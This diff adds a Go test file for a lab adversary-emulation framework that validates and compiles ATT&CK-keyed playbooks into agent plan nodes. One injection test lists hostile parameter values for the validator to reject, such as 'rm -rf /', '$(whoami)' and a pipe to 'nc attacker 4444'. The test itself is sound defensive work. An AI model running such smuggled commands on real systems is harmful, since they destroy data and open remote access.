@@ -1,0 +1,496 @@
+package playbooks
+
+import (
+	"reflect"
+	"sort"
+	"strings"
+	"testing"
+
+	"github.com/stretchr/testify/require"
+)
+
+func baseTechnique() PlaybookTechnique {
+	return PlaybookTechnique{
+		ID:                   "T1046",
+		Tactic:               "discovery",
+		Name:                 "Network Service Discovery",
+		NodeRole:             "recon",
+		Title:                "Scan target ports",
+		Instructions:         "Scan {{target}} with the explicit port list.",
+		ToolAllowlist:        []string{"nmap_scan"},
+		RequiresCapabilities: []string{"l3_gateway"},
+		RequiresCredentials:  []string{},
+		Preconditions:        []string{"{{target}} is in scope"},
+		Inputs:               map[string]any{"targets": []any{"{{target}}"}, "ports": "80,443"},
+		ExpectedEvidence:     []string{"Normalized scan artifact"},
+		Risk:                 "medium",
+		ApprovalHint:         "none",
+		StepUpClasses:        []string{},
+		Cleanup:              []PlaybookCleanupEntry{},
+		Detection:            []string{"Connect scan from the lab runner"},
+		Verification:         "Confirm {{target}} was scanned and the artifact parses.",
+		DependsOn:            []int{},
+	}
+}
+
+func baseSpec() PlaybookSpec {
+	return PlaybookSpec{
+		Name:           "test-playbook",
+		Version:        "1",
+		Profile:        "apt",
+		Description:    "test playbook",
+		Environment:    "lab",
+		License:        "Apache-2.0",
+		LicenseNote:    "test fixture",
+		Params:         []PlaybookParam{{Name: "target", Type: "ip", Required: true}},
+		Techniques:     []PlaybookTechnique{baseTechnique()},
+		StopConditions: []string{"operator stop"},
+		Cleanup:        []string{"remove staged files"},
+	}
+}
+
+func validParams() map[string]string {
+	return map[string]string{"target": "10.10.0.5"}
+}
+
+func requireInvalid(t *testing.T, spec PlaybookSpec, want string) {
+	t.Helper()
+	err := ValidateSpec(spec)
+	require.Error(t, err)
+	if want != "" {
+		require.Contains(t, err.Error(), want)
+	}
+}
+
+func TestPlaybookValidateRejectsUnknownToolAndBadTechnique(t *testing.T) {
+	spec := baseSpec()
+	require.NoError(t, ValidateSpec(spec))
+	require.NoError(t, ValidateParams(spec, validParams()))
+
+	t.Run("unknown tool", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].ToolAllowlist = []string{"bogus_tool"}
+		requireInvalid(t, s, "unknown tool")
+	})
+
+	t.Run("tool role mismatch", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].NodeRole = "recon"
+		s.Techniques[0].ToolAllowlist = []string{"impacket_action"}
+		requireInvalid(t, s, "does not allow agent role")
+	})
+
+	t.Run("bad attack id", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].ID = "T-Rex"
+		requireInvalid(t, s, "unknown or unverified ATT&CK")
+	})
+
+	t.Run("unverified attack id", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].ID = "T9999"
+		requireInvalid(t, s, "unknown or unverified ATT&CK")
+	})
+
+	t.Run("attack tactic mismatch", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].ID = "T1558.003"
+		s.Techniques[0].Tactic = "discovery"
+		requireInvalid(t, s, "does not match verified tactic")
+	})
+
+	t.Run("invalid role", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].NodeRole = "supervisor"
+		requireInvalid(t, s, "invalid node_role")
+	})
+
+	t.Run("invalid risk and approval", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].Risk = "extreme"
+		requireInvalid(t, s, "invalid risk")
+
+		s = baseSpec()
+		s.Techniques[0].ApprovalHint = "maybe"
+		requireInvalid(t, s, "invalid approval_hint")
+	})
+
+	t.Run("secret keys and literals", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].Inputs["password"] = "hunter2"
+		requireInvalid(t, s, "secret/password input keys")
+
+		s = baseSpec()
+		s.Techniques[0].Inputs["api_key"] = "value"
+		requireInvalid(t, s, "secret/password input keys")
+
+		s = baseSpec()
+		s.Techniques[0].Inputs["note"] = "AKIAIOSFODNN7EXAMPLE"
+		requireInvalid(t, s, "looks like a secret")
+
+		s = baseSpec()
+		s.Techniques[0].Inputs["note"] = "password=hunter2"
+		requireInvalid(t, s, "looks like a secret")
+	})
+
+	t.Run("secret params rejected", func(t *testing.T) {
+		s := baseSpec()
+		s.Params = append(s.Params, PlaybookParam{Name: "password", Type: "string", Required: true})
+		requireInvalid(t, s, "secret/password params are not allowed")
+
+		s = baseSpec()
+		s.Params = append(s.Params, PlaybookParam{Name: "cert_password", Type: "string", Required: true})
+		requireInvalid(t, s, "secret/password params are not allowed")
+	})
+
+	t.Run("literal credential ref rejected", func(t *testing.T) {
+		s := baseSpec()
+		s.Params = append(s.Params, PlaybookParam{Name: "credential_ref", Type: "credential_ref", Required: true})
+		s.Techniques[0].Inputs["credential_ref"] = "cred-literal"
+		requireInvalid(t, s, "literal credential values are not allowed")
+	})
+
+	t.Run("credential placeholder accepted", func(t *testing.T) {
+		s := baseSpec()
+		s.Params = append(s.Params, PlaybookParam{Name: "credential_ref", Type: "credential_ref", Required: true})
+		s.Techniques[0].Inputs["credential_ref"] = "{{credential_ref}}"
+		s.Techniques[0].RequiresCredentials = []string{"credential_ref"}
+		require.NoError(t, ValidateSpec(s))
+		params := validParams()
+		params["credential_ref"] = "cred-1"
+		require.NoError(t, ValidateParams(s, params))
+	})
+
+	t.Run("cloud credential and account params accepted", func(t *testing.T) {
+		s := baseSpec()
+		s.Params = append(s.Params,
+			PlaybookParam{Name: "cloud_account_id", Type: "cloud_account_id", Required: true},
+			PlaybookParam{Name: "cloud_credential_ref", Type: "cloud_credential_ref", Required: true},
+		)
+		s.Techniques[0].ToolAllowlist = []string{"cloud_enum_scan"}
+		s.Techniques[0].Inputs = map[string]any{
+			"cloud_account_id":     "{{cloud_account_id}}",
+			"cloud_credential_ref": "{{cloud_credential_ref}}",
+		}
+		s.Techniques[0].RequiresCredentials = []string{"cloud_account_id", "cloud_credential_ref"}
+		require.NoError(t, ValidateSpec(s))
+		params := validParams()
+		params["cloud_account_id"] = "123456789012"
+		params["cloud_credential_ref"] = "cloud-cred-1"
+		require.NoError(t, ValidateParams(s, params))
+		plan, err := Compile(s, params, "pb-cloud")
+		require.NoError(t, err)
+		require.NotEmpty(t, plan.AddNodes)
+		require.Contains(t, plan.AddNodes[0].Instructions, `"cloud_account_id":"123456789012"`)
+	})
+
+	t.Run("cloud credential-ref params compile", func(t *testing.T) {
+		s := baseSpec()
+		s.Params = append(s.Params,
+			PlaybookParam{Name: "credential_ref", Type: "credential_ref", Required: true},
+			PlaybookParam{Name: "cloud_account_id", Type: "cloud_account_id", Required: true},
+		)
+		s.Techniques[0].ToolAllowlist = []string{"cloud_enum_scan"}
+		s.Techniques[0].Inputs = map[string]any{
+			"cloud_account_id": "{{cloud_account_id}}",
+			"credential_ref":   "{{credential_ref}}",
+		}
+		s.Techniques[0].RequiresCredentials = []string{"credential_ref", "cloud_account_id"}
+		require.NoError(t, ValidateSpec(s))
+		params := validParams()
+		params["credential_ref"] = "cred-1"
+		params["cloud_account_id"] = "123456789012"
+		require.NoError(t, ValidateParams(s, params))
+		plan, err := Compile(s, params, "pb-cloud-ref")
+		require.NoError(t, err)
+		require.NotEmpty(t, plan.AddNodes)
+		require.Contains(t, plan.AddNodes[0].Instructions, `"credential_ref":"cred-1"`)
+		require.Contains(t, plan.AddNodes[0].Instructions, `"cloud_account_id":"123456789012"`)
+	})
+
+	t.Run("persistence requires cleanup", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].ID = "T1053.005"
+		s.Techniques[0].Tactic = "persistence"
+		s.Techniques[0].Name = "Scheduled Task"
+		s.Techniques[0].NodeRole = "exploit"
+		s.Techniques[0].ToolAllowlist = []string{"winrm_powershell"}
+		s.Techniques[0].ApprovalHint = "step_up"
+		s.Techniques[0].StepUpClasses = []string{"persistence"}
+		requireInvalid(t, s, "persistence techniques require at least one cleanup entry")
+		s.Techniques[0].Cleanup = []PlaybookCleanupEntry{{Kind: "persistence", Description: "delete task"}}
+		require.NoError(t, ValidateSpec(s))
+	})
+
+	t.Run("invalid cleanup kind", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].Cleanup = []PlaybookCleanupEntry{{Kind: "nonsense", Description: "x"}}
+		requireInvalid(t, s, "invalid cleanup kind")
+	})
+
+	t.Run("unknown placeholder and undeclared param", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].Instructions = "Scan {{missing}}"
+		requireInvalid(t, s, "undeclared param")
+
+		s = baseSpec()
+		s.Techniques[0].Inputs["targets"] = []any{"{{missing}}"}
+		requireInvalid(t, s, "undeclared param")
+
+		s = baseSpec()
+		s.Params = nil
+		requireInvalid(t, s, "undeclared param")
+	})
+
+	t.Run("bad placeholder syntax", func(t *testing.T) {
+		for _, tmpl := range []string{"Scan {target}", "Scan target}", "Scan {{target}", "Scan {{tar get}}", "Scan {{target}}}"} {
+			s := baseSpec()
+			s.Techniques[0].Instructions = tmpl
+			requireInvalid(t, s, "")
+		}
+	})
+
+	t.Run("depends bounds and duplicates", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].DependsOn = []int{0}
+		requireInvalid(t, s, "must be in [0,0)")
+
+		s = baseSpec()
+		second := baseTechnique()
+		second.ID = "T1018"
+		second.Name = "Remote System Discovery"
+		second.Title = "Second"
+		second.Instructions = "Also scan {{target}}"
+		second.DependsOn = []int{0, 0}
+		s.Techniques = append(s.Techniques, second)
+		requireInvalid(t, s, "duplicate depends_on")
+
+		s = baseSpec()
+		second = baseTechnique()
+		second.ID = "T1018"
+		second.Name = "Remote System Discovery"
+		second.Title = "Second"
+		second.Instructions = "Also scan {{target}}"
+		second.DependsOn = []int{3}
+		s.Techniques = append(s.Techniques, second)
+		requireInvalid(t, s, "must be in [0,1)")
+	})
+
+	t.Run("duplicate technique id", func(t *testing.T) {
+		s := baseSpec()
+		second := baseTechnique()
+		second.DependsOn = []int{0}
+		s.Techniques = append(s.Techniques, second)
+		requireInvalid(t, s, "duplicate ATT&CK technique id")
+	})
+
+	t.Run("unsupported input value", func(t *testing.T) {
+		s := baseSpec()
+		s.Techniques[0].Inputs["extra"] = map[string]any{"a": "b"}
+		requireInvalid(t, s, "unsupported input value type")
+	})
+}
+
+func TestPlaybookParamsRejectInjection(t *testing.T) {
+	spec := baseSpec()
+	good := validParams()
+	require.NoError(t, ValidateParams(spec, good))
+
+	for _, bad := range []string{
+		"10.10.0.5; rm -rf /",
+		"10.10.0.5 && whoami",
+		"10.10.0.5 | nc attacker 4444",
+		"$(whoami)",
+		"10.10.0.5`id`",
+		"10.10.0.5\r\nmalicious",
+		"10.10.0.5 {target}",
+	} {
+		params := validParams()
+		params["target"] = bad
+		require.Error(t, ValidateParams(spec, params), "param %q should be rejected", bad)
+	}
+	require.ErrorContains(t, ValidateParams(spec, map[string]string{"target": "10.10.0.5", "unknown": "x"}), "unknown playbook param")
+	require.ErrorContains(t, ValidateParams(spec, map[string]string{}), "required playbook param")
+}
+
+func TestDecodeSpecStrict(t *testing.T) {
+	good, err := MarshalSpec(baseSpec())
+	require.NoError(t, err)
+	_, err = DecodeSpec(good)
+	require.NoError(t, err)
+
+	_, err = DecodeSpec([]byte(`{"name":"x","version":"1","profile":"apt","description":"d","params":[],"techniques":[],"stop_conditions":[],"cleanup":[],"environment":"lab","unknown":true}`))
+	require.ErrorContains(t, err, "unknown field")
+
+	_, err = DecodeSpec(append(append([]byte{}, good...), []byte(` {}`)...))
+	require.ErrorContains(t, err, "trailing")
+
+	_, err = DecodeSpec([]byte(`{"name":`))
+	require.Error(t, err)
+}
+
+func TestCatalogAllValid(t *testing.T) {
+	specs, err := LoadCatalog()
+	require.NoError(t, err)
+	require.Len(t, specs, 4)
+	names := make([]string, 0, len(specs))
+	for _, spec := range specs {
+		names = append(names, spec.Name)
+	}
+	sort.Strings(names)
+	require.Equal(t, []string{
+		"ad-credential-access", "ad-enumeration", "ad-lateral-movement-lab", "ad-persistence-cleanup-lab",
+	}, names)
+
+	for _, spec := range specs {
+		require.NoError(t, ValidateSpec(spec), spec.Name)
+		require.NotEqual(t, "ad-emulation-chain", spec.Name)
+		params := catalogParams(spec)
+		require.NoError(t, ValidateParams(spec, params), spec.Name)
+		compiled, err := CompileWithContext(spec, params, "catalog-"+spec.Name)
+		require.NoError(t, err, spec.Name)
+		require.Len(t, compiled.Plan.AddNodes, len(spec.Techniques)+1)
+		require.Len(t, compiled.TechniqueContext, len(spec.Techniques)+1)
+		for _, t2 := range spec.Techniques {
+			require.True(t, IsVerifiedTechnique(t2.ID), "%s uses unverified %s", spec.Name, t2.ID)
+			require.NotEmpty(t, t2.ToolAllowlist)
+			require.NotEmpty(t, t2.Verification)
+		}
+		if spec.Name == "ad-persistence-cleanup-lab" {
+			for _, t2 := range spec.Techniques {
+				require.NotEmpty(t, t2.Cleanup, "persistence technique %s needs cleanup", t2.ID)
+			}
+		}
+	}
+	for _, name := range []string{"ad-enumeration", "ad-credential-access", "ad-lateral-movement-lab", "ad-persistence-cleanup-lab"} {
+		_, err := LoadCatalogSpec(name)
+		require.NoError(t, err)
+	}
+}
+
+func catalogParams(spec PlaybookSpec) map[string]string {
+	params := map[string]string{}
+	for _, p := range spec.Params {
+		if !p.Required {
+			continue
+		}
+		switch p.Name {
+		case "domain":
+			params[p.Name] = "lab.rt"
+		case "dc_ip", "target":
+			params[p.Name] = "10.10.0.5"
+		case "credential_ref":
+			params[p.Name] = "cred-1"
+		case "cloud_credential_ref":
+			params[p.Name] = "cloud-cred-1"
+		case "cloud_account_id":
+			params[p.Name] = "123456789012"
+		case "lab_user":
+			params[p.Name] = "rtlabuser"
+		default:
+			params[p.Name] = "value"
+		}
+	}
+	return params
+}
+
+func TestCompilePlaybookToPlanNodes(t *testing.T) {
+	spec := baseSpec()
+	second := baseTechnique()
+	second.ID = "T1018"
+	second.Name = "Remote System Discovery"
+	second.Title = "Second scan"
+	second.Instructions = "Re-scan {{target}} after the first pass."
+	second.DependsOn = []int{0}
+	spec.Techniques = append(spec.Techniques, second)
+	params := validParams()
+
+	plan, err := Compile(spec, params, "pb-1")
+	require.NoError(t, err)
+	require.Len(t, plan.AddNodes, 3)
+	require.Contains(t, plan.Rationale, "test-playbook v1")
+	require.Equal(t, "T1046 Network Service Discovery", plan.AddNodes[0].Title)
+	require.Equal(t, "recon", plan.AddNodes[0].AgentRole)
+	require.Equal(t, []string{"nmap_scan"}, plan.AddNodes[0].ToolIntent)
+	require.Empty(t, plan.AddNodes[0].DependsOnNodeIDs)
+	require.Equal(t, "Normalized scan artifact", plan.AddNodes[0].ExpectedOutput)
+	require.Contains(t, plan.AddNodes[0].SuccessCriteria, "10.10.0.5")
+	require.Contains(t, plan.AddNodes[0].Instructions, "ATT&CK: T1046 (discovery)")
+	require.Contains(t, plan.AddNodes[0].Instructions, "Inputs JSON: {\"ports\":\"80,443\",\"targets\":[\"10.10.0.5\"]}")
+	require.Equal(t, []string{"pb-pb-1-t0"}, plan.AddNodes[1].DependsOnNodeIDs)
+
+	final := plan.AddNodes[2]
+	require.Equal(t, "Verify evidence and cleanup (test-playbook)", final.Title)
+	require.Equal(t, "verifier", final.AgentRole)
+	require.Empty(t, final.ToolIntent)
+	require.Equal(t, []string{"pb-pb-1-t1"}, final.DependsOnNodeIDs)
+	require.Equal(t, "verification summary and cleanup attestation reference", final.ExpectedOutput)
+	require.Contains(t, final.SuccessCriteria, "cleanup actions done with attestation")
+	require.Contains(t, final.Instructions, "Do not execute new offensive actions")
+	require.Contains(t, final.Instructions, "remove staged files")
+	require.Len(t, plan.Edges, 2)
+	require.Equal(t, "depends_on", plan.Edges[0].Kind)
+	require.Equal(t, "pb-pb-1-t0", plan.Edges[0].From)
+	require.Equal(t, "pb-pb-1-t1", plan.Edges[0].To)
+	require.Equal(t, "pb-pb-1-verify-cleanup", plan.Edges[1].To)
+
+	compiled, err := CompileWithContext(spec, params, "pb-1")
+	require.NoError(t, err)
+	require.Equal(t, plan, compiled.Plan)
+	require.Len(t, compiled.TechniqueContext, 3)
+	require.Equal(t, "T1046", compiled.TechniqueContext[0]["technique_id"])
+	require.Equal(t, "pb-pb-1-t0", compiled.TechniqueContext[0]["node_id"])
+	require.Contains(t, compiled.TechniqueContext[0]["verification"], "10.10.0.5")
+	require.Equal(t, "verify_cleanup", compiled.TechniqueContext[2]["kind"])
+	require.Contains(t, compiled.TechniqueContext[2]["cleanup"], "remove staged files")
+
+	again, err := Compile(spec, params, "pb-1")
+	require.NoError(t, err)
+	require.True(t, reflect.DeepEqual(plan, again), "compile must be deterministic")
+
+	other, err := Compile(spec, params, "pb-2")
+	require.NoError(t, err)
+	require.Equal(t, "pb-pb-2-t0", other.AddNodes[1].DependsOnNodeIDs[0])
+	require.Equal(t, "pb-pb-2-t1", other.AddNodes[2].DependsOnNodeIDs[0])
+	require.Equal(t, "pb-pb-2-verify-cleanup", other.Edges[1].To)
+}
+
+func TestCompileRejectsBadParams(t *testing.T) {
+	spec := baseSpec()
+	_, err := Compile(spec, map[string]string{}, "pb-1")
+	require.ErrorContains(t, err, "required playbook param")
+
+	_, err = Compile(spec, map[string]string{"target": "not-an-ip"}, "pb-1")
+	require.ErrorContains(t, err, "valid IP")
+
+	_, err = Compile(spec, map[string]string{"target": "10.10.0.5", "extra": "x"}, "pb-1")
+	require.ErrorContains(t, err, "unknown playbook param")
+
+	_, err = Compile(spec, map[string]string{"target": "10.10.0.5;id"}, "pb-1")
+	require.ErrorContains(t, err, "forbidden characters")
+
+	// A placeholder for an optional param with no value fails strictly.
+	spec.Params = append(spec.Params, PlaybookParam{Name: "optional_note", Type: "string", Required: false})
+	spec.Techniques[0].Instructions = "Use {{optional_note}}"
+	_, err = Compile(spec, validParams(), "pb-1")
+	require.ErrorContains(t, err, "has no value")
+}
+
+func TestAttackIDs(t *testing.T) {
+	ids := VerifiedTechniqueIDs()
+	require.NotEmpty(t, ids)
+	require.True(t, sort.StringsAreSorted(ids))
+	for _, id := range ids {
+		tech, ok := LookupTechnique(id)
+		require.True(t, ok)
+		require.Equal(t, id, tech.ID)
+		require.NotEmpty(t, tech.Tactic)
+		require.NotEmpty(t, tech.Name)
+		require.False(t, strings.ContainsAny(id, " -"))
+	}
+	require.True(t, IsVerifiedTechnique("T1003.006"))
+	require.False(t, IsVerifiedTechnique("T9999"))
+	require.False(t, IsVerifiedTechnique("T-Rex"))
+	require.Equal(t, "Network Service Discovery", TechniqueName("T1046"))
+	require.Equal(t, "T9999", TechniqueName("T9999"))
+}
